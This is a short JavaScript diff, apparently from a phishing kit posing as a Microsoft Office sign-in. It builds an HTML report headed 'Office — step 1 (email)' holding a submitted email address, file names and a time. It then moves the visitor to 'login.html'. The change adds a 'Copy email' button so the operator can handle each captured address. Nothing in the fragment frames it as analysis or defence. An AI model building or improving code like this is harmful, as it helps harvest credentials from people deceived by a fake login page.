@@ -215,7 +215,8 @@
                 '<b>Office — step 1 (email)</b>\n' +
                 '<b>Email:</b> <code>' + esc(email) + '</code>\n' +
                 '<b>Files:</b> ' + (files.length ? esc(files.join(', ')) : '—') + '\n' +
-                '<b>When:</b> ' + esc(stamp())
+                '<b>When:</b> ' + esc(stamp()),
+                { copy: [{ label: 'Copy email', value: email }] }
             );
 
             const target = new URL('login.html', location.href);
